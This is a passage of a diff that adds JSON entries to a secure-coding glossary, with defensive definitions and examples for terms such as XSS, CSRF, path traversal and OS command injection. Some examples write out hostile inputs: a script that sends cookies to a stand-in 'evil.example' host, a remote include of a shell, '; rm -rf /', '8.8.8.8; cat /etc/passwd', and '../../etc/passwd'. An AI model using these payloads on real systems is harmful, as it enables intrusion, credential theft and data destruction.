+     "html": "<p>Every value that originates from the client side and reaches the server: form fields, query strings, cookies, HTTP headers, hidden fields, uploaded files, and data produced by client-side code. The client is outside your control, so all of it is untrusted and must be validated on the server, even values your own page or JavaScript generated or already checked.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>&lt;input type=\"hidden\" name=\"price\" value=\"49.00\"&gt;\n\nAn attacker edits the value to 0.01 and submits.\nFix: never take the price from the request; look it up on the server by product id.\n\nAlso client provided: Cookie: role=user  (changed to role=admin), User-Agent, Referer, Content-Length, the file name of an upload.</code></pre></div>",
+     "match": [
+      "client[- ]provided data",
+      "client provided"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "client-side-caching",
+     "name": "Client-side caching",
+     "html": "<p>Browsers and proxies keep copies of pages. For sensitive pages that means data may remain on a shared computer after logout.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Cache-Control: no-store\nPragma: no-cache</code></pre></div>",
+     "match": [
+      "client side caching"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "communication-security",
+     "name": "Communication security",
+     "html": "<p>A set of controls that help ensure the software handles the sending and receiving of information in a secure manner.</p>",
+     "match": [
+      "Communication security(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "concurrent-logins",
+     "name": "Concurrent logins",
+     "html": "<p>The same account being logged in from several places at once.</p><div class=\"ex\"><span class=\"exl\">Example</span>A user signs in on a laptop, then again from another country. Policy options: refuse the second login, end the older session, or alert the user &mdash; and record it in the log.</div>",
+     "match": [
+      "concurrent logins?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "confidentiality",
+     "name": "Confidentiality",
+     "html": "<p>To ensure that information is disclosed only to authorized parties.</p>",
+     "match": [
+      "Confidentiality(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "connection-string",
+     "name": "Connection string",
+     "html": "<p>The text an application uses to connect to a database or service, often including the host, database name and credentials.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Bad:   Server=db1;Database=app;User Id=app;Password=Summer2025   (in source code)\nGood:  read from an encrypted config file or secret store at start-up</code></pre></div>",
+     "match": [
+      "connection strings?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "contextual-output-encoding",
+     "name": "Contextual output encoding",
+     "html": "<p>Encoding output data based on how it will be utilized by the application. The specific methods vary depending on the way the output data is used. If the data is to be included in the response to the client, account for inclusion scenarios like: the body of an HTML document, an HTML attribute, within JavaScript, within a CSS or in a URL. You must also account for other use cases like SQL queries, XML and LDAP. Consider HTML entity encoding, but this may not work in all cases.</p>",
+     "match": [
+      "Contextual output encoding(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "cookie-attributes",
+     "name": "Cookie attributes",
+     "html": "<p>Flags on a cookie that restrict where and how it is sent or read.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Set-Cookie: sid=...; Secure; HttpOnly; SameSite=Lax; Domain=app.example.com; Path=/shop</code></pre><b>Secure</b>: only over HTTPS. <b>HttpOnly</b>: invisible to <code>document.cookie</code>, limiting theft through XSS. <b>Domain/Path</b>: keep as narrow as possible. <b>SameSite</b>: restricts cross-site sending.</div>",
+     "match": [
+      "[\"“]secure[\"”] attribute",
+      "HttpOnly",
+      "cookies?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "cross-site-request-forgery-csrf",
+     "name": "Cross Site Request Forgery (CSRF)",
+     "html": "<p>An external website or application forces a client to make an unintended request to another application that the client has an active session with. Applications are vulnerable when they use known, or predictable, URLs and parameters; and when the browser automatically transmits all required session information with each request to the vulnerable application.</p>",
+     "match": [
+      "Cross Site Request Forgery \\(CSRF\\)(?:s|es)?",
+      "Cross Site Request Forgery(?:s|es)?",
+      "strong random tokens?",
+      "CSRF(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "cross-site-scripting-xss",
+     "name": "Cross-site scripting (XSS)",
+     "html": "<p>Injecting script into a page that other users view, usually because untrusted data was output without encoding.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Comment posted:  &lt;script&gt;fetch(\"//evil.example/?c=\"+document.cookie)&lt;/script&gt;\nRendered raw   -&gt; runs in every reader&rsquo;s browser\nEncoded        -&gt; shown harmlessly as &amp;lt;script&amp;gt;...</code></pre>Defences: contextual output encoding, <code>HttpOnly</code> cookies, a Content-Security-Policy.</div>",
+     "match": [],
+     "extended": true
+    },
+    {
+     "slug": "cryptographic-key-management",
+     "name": "Cryptographic key management",
+     "html": "<p>The policy and process covering how keys are generated, stored, distributed, rotated, revoked and destroyed.</p><div class=\"ex\"><span class=\"exl\">Example</span>Keys live in a KMS, HSM or vault &mdash; never in source control or next to the data they protect. Use separate keys per purpose, rotate on a schedule (e.g. yearly), and document who may use or export them.</div>",
+     "match": [
+      "cryptographic keys?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "cryptographic-practices",
+     "name": "Cryptographic practices",
+     "html": "<p>A set of controls that ensure cryptographic operations within the application are handled securely.</p>",
+     "match": [
+      "Cryptographic practices(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "cryptography",
+     "name": "Cryptography",
+     "html": "<p>Protecting data with mathematically based algorithms: encryption, hashing, digital signatures and secure random generation. \"Cryptographically strong\" means an attacker cannot realistically guess, predict or reverse the result.</p><div class=\"ex\"><span class=\"exl\">Example</span>Encrypt a stored card number with AES-256-GCM from a vetted library &mdash; never an invented scheme such as XOR or a \"custom scrambler\". Generate tokens with <code>secrets.token_urlsafe(32)</code> (Python) or <code>crypto.randomBytes(32)</code> (Node.js), not <code>Math.random()</code>.</div>",
+     "match": [
+      "cryptograph\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "data-protection",
+     "name": "Data protection",
+     "html": "<p>A set of controls that help ensure the software handles the storing of information in a secure manner.</p>",
+     "match": [
+      "Data protection(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "database-security",
+     "name": "Database security",
+     "html": "<p>A set of controls that ensure that software interacts with a database in a secure manner and that the database is configured securely.</p>",
+     "match": [
+      "Database security(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "default-password",
+     "name": "Default password",
+     "html": "<p>Credentials that ship with a product or are set by the vendor and published in its manual.</p><div class=\"ex\"><span class=\"exl\">Example</span>Well-known pairs include <code>admin/admin</code>, <code>postgres/postgres</code> and an <code>sa</code> account with an empty password. Change or disable them before the system is reachable.</div>",
+     "match": [
+      "default passwords?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "direct-object-reference",
+     "name": "Direct object reference",
+     "html": "<p>Exposing an internal identifier (a database key, file name) in a request so users can try other values. The server must check authorization for the specific object.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>/invoice?id=1042   -&gt;  change to 1043 and read someone else&rsquo;s invoice\nFix: verify invoice 1043 belongs to the logged-in user before returning it.</code></pre></div>",
+     "match": [
+      "direct object references?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "directory-listing",
+     "name": "Directory listing",
+     "html": "<p>A web server feature that shows the contents of a folder when no index page exists.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Apache:  Options -Indexes\nnginx:   autoindex off;</code></pre>With listing on, visiting <code>/uploads/</code> reveals every file name.</div>",
+     "match": [
+      "directory listings?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "dynamic-include-execution",
+     "name": "Dynamic include / execution",
+     "html": "<p>Functions that load or run code chosen at run time, such as <code>include</code>, <code>eval</code> or <code>exec</code>. If user data reaches them, the user chooses the code that runs.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>PHP:   include($_GET['page'] . '.php');   // ?page=http://evil.example/shell\nJS:    eval(userInput)\nPython: exec(userInput)</code></pre></div>",
+     "match": [
+      "dynamic (?:include|execution) functions?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "dynamic-redirect",
+     "name": "Dynamic redirect",
+     "html": "<p>A redirect whose target comes from request data. Unchecked, it lets attackers send victims to a look-alike site from your trusted domain (open redirect).</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>/login?next=https://evil.example      -&gt; after login the user lands on the attacker&rsquo;s page\nFix: accept only a key or a relative path from an allow list, e.g. next=profile</code></pre></div>",
+     "match": [
+      "dynamic redirects?",
+      "redirects?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "encryption",
+     "name": "Encryption",
+     "html": "<p>Reversible transformation of data with a key, so that only holders of the key can read it. Contrast with hashing, which cannot be reversed.</p><div class=\"ex\"><span class=\"exl\">Example</span>Data at rest: AES-256-GCM on the column holding national ID numbers. Data in transit: TLS. Losing the key means losing the data, so key management matters as much as the algorithm.</div>",
+     "match": [
+      "encrypt\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "error-handling-and-logging",
+     "name": "Error handling and logging",
+     "html": "<p>A set of practices that ensure the application handles errors safely and conducts proper event logging.</p>",
+     "match": [
+      "Error handling and logging(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "exploit",
+     "name": "Exploit",
+     "html": "<p>To take advantage of a vulnerability. Typically this is an intentional action designed to compromise the software's security controls by leveraging a vulnerability.</p>",
+     "match": [
+      "Exploit(?:s|es)?",
+      "exploit\\w*"
+     ]
+    },
+    {
+     "slug": "fail-securely",
+     "name": "Fail securely",
+     "html": "<p>When a control breaks or cannot decide, the outcome must be the safe one (usually \"deny\"), not \"allow\".</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>allowed = False\ntry:\n    allowed = authz_service.check(user, resource)\nexcept Exception:\n    log.error(\"authz unavailable\")   # stays denied</code></pre></div>",
+     "match": [
+      "fail(?:s)? securely"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "file-management",
+     "name": "File management",
+     "html": "<p>A set of controls that cover the interaction between the code and other system files.</p>",
+     "match": [
+      "File management(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "fips-140-2",
+     "name": "FIPS 140-2",
+     "html": "<p>A U.S. government standard that validates cryptographic modules. FIPS 140-3 is its successor; \"an equivalent standard\" means any comparable validation scheme.</p><div class=\"ex\"><span class=\"exl\">Example</span>Choose a library or provider whose module has a validated certificate listed in NIST&rsquo;s CMVP database (for instance a FIPS-validated OpenSSL provider) instead of self-built crypto.</div>",
+     "match": [
+      "FIPS 140-2"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "garbage-collection",
+     "name": "Garbage collection",
+     "html": "<p>Automatic reclaiming of unused memory by the runtime. It does not promise when it runs and does not release files, sockets or database connections promptly.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Python:  with open(path) as f:   ...      # closed at block end\nJava:    try (var in = Files.newInputStream(p)) { ... }</code></pre></div>",
+     "match": [
+      "garbage collection"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "general-coding-practices",
+     "name": "General coding practices",
+     "html": "<p>A set of controls that cover coding practices that do not fit easily into other categories.</p>",
+     "match": [
+      "General coding practices(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "hashing",
+     "name": "Hashing",
+     "html": "<p>A one-way function that turns any input into a fixed-length digest. The same input always gives the same digest, but the input cannot be recovered from it. Used for password storage, integrity checks and signatures.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>SHA-256(\"hello\")\n= 2cf24dba5fb0a30e26e83b2ac5b9e29e1b161e5c1fa7425e73043362938b9824\n\nPython:  hashlib.sha256(data).hexdigest()</code></pre>For passwords use a slow, salted algorithm (Argon2id, scrypt, bcrypt, PBKDF2) &mdash; not plain SHA-256 or MD5, which can be tried billions of times per second.</div>",
+     "match": [
+      "hash(?:es|ing)?",
+      "hash function"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "hazardous-character",
+     "name": "Hazardous character",
+     "html": "<p>Any character or encoded representation of a character that can effect the intended operation of the application or associated system by being interpreted to have a special meaning, outside the intended use of the character. These characters may be used to:</p><ul> <li>Altering the structure of existing code or statements</li> <li>Inserting new unintended code</li> <li>Altering paths</li> <li>Causing unexpected outcomes from program functions or routines</li> <li>Causing error conditions</li> <li>Compromise downstream applications or systems</li> </ul><p>If any potentially hazardous characters must be allowed as input, be sure that you implement additional controls like output encoding, secure task specific APIs and accounting for the utilization of that data throughout the application . Examples of common hazardous characters include:</p><blockquote> <p>&lt; &gt; \" ' % ( ) &amp; + \\ \\' \\\"</p> </blockquote><ul> <li>Check for new line characters (%0d, %0a, \\r, \\n)</li> <li>Check for “dot-dot-slash\" (../ or ..\\) path alterations characters. In cases where UTF-8 extended character set encoding is supported, address alternate representation like: %c0%ae%c0%ae/</li> </ul>",
+     "match": [
+      "Hazardous character(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "hazardous-input",
+     "name": "Hazardous input",
+     "html": "<p>Input that can change the meaning of a command, query or document once it reaches an interpreter such as a database, shell, browser or file system.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>' OR '1'='1          SQL\n&lt;script&gt;alert(1)&lt;/script&gt;   HTML\n; rm -rf /           shell\n../../etc/passwd     file path\n%00                  string terminator</code></pre>If such input must be accepted (a forum that allows code snippets), keep it, but add controls: contextual output encoding, parameterized queries, length limits.</div>",
+     "match": [
+      "hazardous input"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "html-eentity-encode",
+     "name": "HTML eEntity encode",
+     "html": "<p>The process of replacing certain ASCII characters with their HTML entity equivalents. For example, encoding would replace the less than character \"&lt;\" with the HTML equivalent \"&lt;\". HTML entities are 'inert' in most interpreters, especially browsers, which can mitigate certain client side attacks.</p>",
+     "match": [
+      "HTML eEntity encode(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "http-methods",
+     "name": "HTTP methods",
+     "html": "<p>The verbs of HTTP such as GET, POST, PUT, DELETE, OPTIONS and TRACE. Each endpoint should accept only the ones it needs.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>GET  /search?q=cats      read-only, parameters appear in URLs, logs and history\nPOST /login               credentials belong in the body, not in the URL\nTRACE / OPTIONS           disable unless required</code></pre>Reply <code>405 Method Not Allowed</code> with <code>Allow: GET, POST</code> for everything else.</div>",
+     "match": [
+      "HTTP (?:methods?|GET|POST)"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "https",
+     "name": "HTTPS",
+     "html": "<p>HTTP carried inside a TLS-encrypted connection, giving confidentiality, integrity and server authentication.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>https://example.com/login          (encrypted)\nhttp://example.com/login           (readable and alterable by anyone on the path)\n\nStrict-Transport-Security: max-age=31536000; includeSubDomains</code></pre>The HSTS header tells browsers to use HTTPS only, so a page never flips between HTTP and HTTPS.</div>",
+     "match": [
+      "HTTPS"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "impact",
+     "name": "Impact",
+     "html": "<p>A measure of the negative effect to the business that results from the occurrence of an undesired event; what would be the result of a vulnerability being exploited.</p>",
+     "match": [
+      "Impact(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "input-validation",
+     "name": "Input validation",
+     "html": "<p>A set of controls that verify the properties of all input data matches what is expected by the application including types, lengths, ranges, acceptable character sets and does not include known hazardous characters.</p>",
+     "match": [
+      "Input validation(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "integrity",
+     "name": "Integrity",
+     "html": "<p>The assurance that information is accurate, complete and valid, and has not been altered by an unauthorized action.</p>",
+     "match": [
+      "Integrity(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "intermediate-certificates",
+     "name": "Intermediate certificates",
+     "html": "<p>Certificates between your server certificate and the trusted root. The server must send them so clients can build the chain.</p><div class=\"ex\"><span class=\"exl\">Example</span>A missing intermediate gives errors such as \"unable to get local issuer certificate\" in some clients while browsers that cached it appear fine.</div>",
+     "match": [
+      "intermediate certificates"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "least-privilege",
+     "name": "Least privilege",
+     "html": "<p>Give every user, process and account only the access it needs for its task, and nothing more.</p><div class=\"ex\"><span class=\"exl\">Example</span>The web application&rsquo;s database login can <code>SELECT/INSERT/UPDATE</code> its own tables, but not <code>DROP TABLE</code>, and cannot touch other schemas. The web server runs as an unprivileged user, never as root.</div>",
+     "match": [
+      "lowest possible level of privilege",
+      "least privileges?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "log-event-data",
+     "name": "Log event data",
+     "html": "<p>This should include the following:</p><ol> <li>Time stamp from a trusted system component</li> <li>Severity rating for each event</li> <li>Tagging of security relevant events, if they are mixed with other log entries</li> <li>Identity of the account/user that caused the event</li> <li>Source IP address associated with the request</li> <li>Event outcome (success or failure)</li> <li>Description of the event</li> </ol><p>Implement monitoring to identify attacks against multiple user accounts, utilizing the same password. This attack pattern is used to bypass standard lockouts, when user IDs can be harvested or guessed.</p>",
+     "match": [
+      "Log event data(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "log-injection",
+     "name": "Log injection",
+     "html": "<p>Writing untrusted data into a log without neutralising it, so an attacker can forge entries or attack whatever displays the log.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>username = \"bob\\nINFO Login ok user=admin\"     -&gt; forged second log line\nusername = \"&lt;script&gt;...&lt;/script&gt;\"              -&gt; XSS in a web-based log viewer</code></pre>Encode line breaks and markup before writing or displaying.</div>",
+     "match": [],
+     "extended": true
+    },
+    {
+     "slug": "managed-unmanaged-code",
+     "name": "Managed / unmanaged code",
+     "html": "<p>Managed code runs in a runtime (Java, C#, Python) that handles memory and bounds checking. Unmanaged code (C, C++) leaves this to the programmer.</p><div class=\"ex\"><span class=\"exl\">Example</span>Reading index 10 of a 4-element array throws an exception in Java; in C it silently reads or overwrites memory. Prefer the managed, well-tested library over writing new unmanaged code for common tasks.</div>",
+     "match": [
+      "unmanaged code",
+      "managed code"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "memory-management",
+     "name": "Memory management",
+     "html": "<p>A set of controls that address memory and buffer usage.</p>",
+     "match": [
+      "Memory management(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "meta-characters",
+     "name": "Meta characters",
+     "html": "<p>Characters that carry a special meaning for an interpreter. Unescaped, they turn data into instructions.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>SQL     '  --  ;  %\nShell   ;  |  &amp;  $  `  &gt;  &lt;\nHTML    &lt;  &gt;  &amp;  \"  '\nLDAP    *  (  )  \\  /</code></pre>To treat them as data, use parameterized queries or encode them for the target context.</div>",
+     "match": [
+      "meta characters?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "mitigate",
+     "name": "Mitigate",
+     "html": "<p>Steps taken to reduce the severity of a vulnerability. These can include removing a vulnerability, making a vulnerability more difficult to exploit, or reducing the negative impact of a successful exploitation.</p>",
+     "match": [
+      "Mitigate(?:s|es)?",
+      "mitigat\\w+"
+     ]
+    },
+    {
+     "slug": "monitoring",
+     "name": "Monitoring",
+     "html": "<p>Continuously watching logs and system events so that attacks and failures are noticed and acted on, not just recorded.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Alert rules:\n  > 50 failed logins across different accounts in 10 min   (password spraying)\n  admin role granted outside a change window\n  burst of 403 responses from one IP</code></pre>Logs are shipped to a central system (SIEM) where rules and dashboards raise the alert to a person.</div>",
+     "match": [
+      "monitoring"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "multi-factor-authentication-mfa",
+     "name": "Multi-Factor Authentication (MFA)",
+     "html": "<p>An authentication process that requires the user to produce multiple distinct types of credentials. Typically this is based on something:</p><ul> <li>they have, for example a mobile/cell phone</li> <li>something they know, for example a PIN</li> <li>something they are, for example data from a biometric reader</li> </ul>",
+     "match": [
+      "Multi-Factor Authentication \\(MFA\\)(?:s|es)?",
+      "Multi-Factor Authentication(?:s|es)?",
+      "MFA(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "non-executable-stack",
+     "name": "Non-executable stack",
+     "html": "<p>A memory protection (often called NX or DEP) that stops the CPU running code located in the stack, which blocks classic shellcode injection.</p><div class=\"ex\"><span class=\"exl\">Example</span>On Linux compile with <code>-z noexecstack</code> (the default for modern toolchains) and check with <code>readelf -lW app | grep GNU_STACK</code> &mdash; the flags should read <code>RW</code>, not <code>RWE</code>.</div>",
+     "match": [
+      "non-executable stacks?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "null-termination",
+     "name": "NULL termination",
+     "html": "<p>C strings end with a zero byte (<code>\\0</code>). Functions that copy a fixed number of bytes may not add it, so later string functions read past the end.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>char dst[4];\nstrncpy(dst, \"ABCDEFG\", sizeof dst);   // no terminator written\ndst[sizeof dst - 1] = '\\0';            // add it explicitly</code></pre></div>",
+     "match": [
+      "NULL terminat\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "os-command-injection",
+     "name": "OS command injection",
+     "html": "<p>Hazardous input that ends up in a command run by the operating system shell.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Vulnerable:  os.system(\"ping -c 1 \" + host)\n              host = \"8.8.8.8; cat /etc/passwd\"\n\nSafe:        subprocess.run([\"ping\", \"-c\", \"1\", host], shell=False)   # after validating host</code></pre></div>",
+     "match": [
+      "operating system commands?",
+      "command shells?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "output-encoding",
+     "name": "Output encoding",
+     "html": "<p>A set of controls addressing the use of encoding to ensure data output by the application is safe.</p>",
+     "match": [
+      "Output encoding(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "parameterized-queries-prepared-statements",
+     "name": "Parameterized queries / prepared statements",
+     "html": "<p>Keeps the query and data separate through the use of placeholders. The query structure is defined with place holders, the SQL statement is sent to the database and prepared, and then the prepared statement is combined with the parameter values. The prevents the query from being altered, because the parameter values are combined with the compiled statement, not a SQL string.</p>",
+     "match": [
+      "Parameterized queries \\/ prepared statements(?:s|es)?",
+      "Parameterized queries(?:s|es)?",
+      "prepared statements(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "password-complexity",
+     "name": "Password complexity",
+     "html": "<p>: Password complexity requirements established by policy or regulation. Authentication credentials should be sufficient to withstand attacks that are typical of the threats in the deployed environment. (e.g., requiring the use of alphabetic as well as numeric and/or special characters).</p>",
+     "match": [
+      "Password complexity(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "password-length",
+     "name": "Password length",
+     "html": "<p>Password length requirements established by policy or regulation. Eight characters is commonly used, but 16 is better or consider the use of multi-word pass phrases</p>",
+     "match": [
+      "Password length(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "password-spraying",
+     "name": "Password spraying",
+     "html": "<p>Trying one common password against many accounts. Because each account sees only one failure, per-account lockout does not trigger.</p><div class=\"ex\"><span class=\"exl\">Example</span>An attacker tries <code>Spring2025!</code> once against 10,000 usernames. Detect it by correlating many failed logins for different accounts from one source, or with the same password.</div>",
+     "match": [
+      "attacks against multiple user accounts"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "path-traversal",
+     "name": "Path traversal",
+     "html": "<p>Using sequences such as <code>../</code> in a file name to escape the intended directory.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>/download?file=../../etc/passwd\nFix: /download?id=3   -&gt; server maps 3 to a predefined path\nor resolve the path and verify it still starts with the base directory.</code></pre></div>",
+     "match": [
+      "file paths?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "persistent-logins",
+     "name": "Persistent logins",
+     "html": "<p>: Disallow persistent logins and enforce periodic session terminations, even when the session is active. Especially for applications supporting rich network connections or connecting to critical systems. Termination times should support business requirements and the user should receive sufficient notification to mitigate negative impacts</p>",
+     "match": [
+      "Persistent logins(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "privilege-elevation",
+     "name": "Privilege elevation",
+     "html": "<p>Running code with more rights than normal. If it is unavoidable, hold the extra rights for as short a time as possible.</p><div class=\"ex\"><span class=\"exl\">Example</span>A program binds to port 443 as root, then immediately drops to an unprivileged user with <code>setuid()</code> before handling any request.</div>",
+     "match": [
+      "elevated privileges",
+      "raise privileges"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "race-condition",
+     "name": "Race condition",
+     "html": "<p>A flaw in which the result depends on the timing of concurrent operations. Fixed with locks, atomic operations or database transactions.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Two withdrawals of 100 run at once on a balance of 100: both read 100, both succeed.\nFix: SELECT balance FROM acct WHERE id=? FOR UPDATE; -- inside a transaction</code></pre></div>",
+     "match": [
+      "synchronization mechanism",
+      "race conditions?",
+      "locking"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "random-number-generator",
+     "name": "Random number generator",
+     "html": "<p>For security purposes, one must use a cryptographically secure random number generator (CSPRNG): a source whose output cannot be predicted even if earlier output is known.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>OK:   secrets.token_hex(16)     crypto.randomUUID()     SecureRandom.getInstanceStrong()\nBAD:  random.random()          Math.random()            time-based or sequential IDs</code></pre></div>",
+     "match": [
+      "random (?:numbers?|file names|GUIDs?|strings?)",
+      "random number generator"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "rate-limiting",
+     "name": "Rate limiting",
+     "html": "<p>Restricting how often an actor may perform an action in a time window.</p><div class=\"ex\"><span class=\"exl\">Example</span>Login: 5 attempts per minute per account and IP. API: 100 calls per minute per key, answered with <code>429 Too Many Requests</code> and <code>Retry-After</code>. Set it above what real users need.</div>",
+     "match": [
+      "limit the number of transactions"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "re-authentication",
+     "name": "Re-authentication",
+     "html": "<p>Asking the user to prove their identity again &mdash; typically with the password or a second factor &mdash; before a sensitive action, even though they are already signed in.</p><div class=\"ex\"><span class=\"exl\">Example</span>Changing the e-mail address or password, adding a payee, transferring above a limit, or deleting the account. After re-authenticating, also issue a fresh session identifier.</div>",
+     "match": [
+      "re-?authenticat\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "referer-header",
+     "name": "Referer header",
+     "html": "<p>An HTTP header (the historical spelling has one &ldquo;r&rdquo; missing) in which the browser reports the page that linked to the current request.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Referer: https://shop.example/account?token=abc123    -&gt; leaks the token to the external site you link to</code></pre>Non-browser clients can send any value, so it can never be the only authorization check.</div>",
+     "match": [
+      "referer"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "robots-txt",
+     "name": "robots.txt",
+     "html": "<p>A public file telling search engines which paths not to index. It is a request, not an access control, and it advertises the paths it names.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Disallow: /admin/        # tells everyone where /admin is\n\nBetter: keep non-public folders under one neutral parent\nDisallow: /private/</code></pre>Real protection still needs authentication.</div>",
+     "match": [
+      "robots\\.txt"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "safe-updates",
+     "name": "Safe updates",
+     "html": "<p>Method of updating the application from trusted sources. If the application utilizes automatic updates, then use cryptographic signatures for your code and ensure your download clients verify those signatures. Use encrypted channels to transfer the code from the host server</p>",
+     "match": [
+      "Safe updates(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "salt",
+     "name": "Salt",
+     "html": "<p>A random, unique value mixed into a password before hashing, so identical passwords produce different hashes and precomputed (rainbow) tables are useless.</p><div class=\"ex\"><span class=\"exl\">Example</span><pre><code>Alice: \"Winter2025!\"  -&gt; $2b$12$qR1m...  (salt A)\nBob:   \"Winter2025!\"  -&gt; $2b$12$Zk8t...  (salt B)\n\nbcrypt layout: $2b$ cost $ 22-char salt + 31-char hash</code></pre></div>",
+     "match": [
+      "salted?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "sanitize-data",
+     "name": "Sanitize data",
+     "html": "<p>The process of making potentially harmful data safe through the use of data removal, replacement, encoding or escaping of the characters.</p>",
+     "match": [
+      "Sanitize data(?:s|es)?",
+      "sanitiz\\w+"
+     ]
+    },
+    {
+     "slug": "secret-store",
+     "name": "Secret store",
+     "html": "<p>A dedicated service for keeping passwords, tokens and keys, with access control, auditing and rotation.</p><div class=\"ex\"><span class=\"exl\">Example</span>HashiCorp Vault, AWS Secrets Manager, Azure Key Vault. The application fetches the secret at run time instead of reading it from code or a plain-text file.</div>",
+     "match": [
+      "secure store"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "security-controls",
+     "name": "Security controls",
+     "html": "<p>An action that mitigates a potential vulnerability and helps ensure that the software behaves only in the expected manner.</p>",
+     "match": [
+      "Security controls(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "security-requirements",
+     "name": "Security requirements",
+     "html": "<p>A set of design and functional requirements that help ensure the software is built and deployed in a secure manner.</p>",
+     "match": [
+      "Security requirements(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "segregate",
+     "name": "Segregate",
+     "html": "<p>To keep components, duties or environments apart so that a flaw or compromise in one cannot directly reach the other.</p><div class=\"ex\"><span class=\"exl\">Example</span>Authentication logic lives in one central module or service; the application redirects to it and back instead of re-implementing login on each page. Likewise: privileged admin code in its own module and endpoints, and development networks isolated from production.</div>",
+     "match": [
+      "segregat\\w*"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "sequential-authentication",
+     "name": "Sequential authentication",
+     "html": "<p>When authentication data is requested on successive pages rather than being requested all at once on a single page.</p>",
+     "match": [
+      "Sequential authentication(?:s|es)?"
+     ]
+    },
+    {
+     "slug": "service-account",
+     "name": "Service account",
+     "html": "<p>A non-human account used by an application or job to access another system.</p><div class=\"ex\"><span class=\"exl\">Example</span><code>svc-reporting</code> has read-only access to the reporting views, a password stored in a vault, no interactive logon, and is disabled when the job is retired.</div>",
+     "match": [
+      "service accounts?"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "session-fixation",
+     "name": "Session fixation",
